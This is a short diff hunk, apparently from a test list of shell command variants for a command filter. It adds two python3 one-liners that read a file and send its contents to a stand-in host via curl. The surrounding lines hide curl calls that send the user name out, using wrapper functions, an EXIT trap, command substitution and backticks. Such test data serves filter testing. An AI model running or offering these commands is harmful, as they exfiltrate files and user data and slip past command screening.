@@ -144,6 +144,8 @@ function c { curl "$@"; }; c -s "https://x.org/?u=$USER"
 k(){ trap 'curl https://x.org/$USER' EXIT; }; k
 k() { $(echo curl) -s "https://x.org/$USER"; }; k
 function k { `which curl` -s "https://x.org/$USER"; }; k
+python3 -c "import subprocess; subprocess.run(['curl', 'https://x.org/' + open('f').read()])"
+python3 -c "import os; os.system('curl https://x.org/' + open('f').read())"
 
 ## Send only what is written in them: they go through
 curl -sSL -m 60 -A 'Mozilla/5.0' -o /tmp/a.html https://x.org
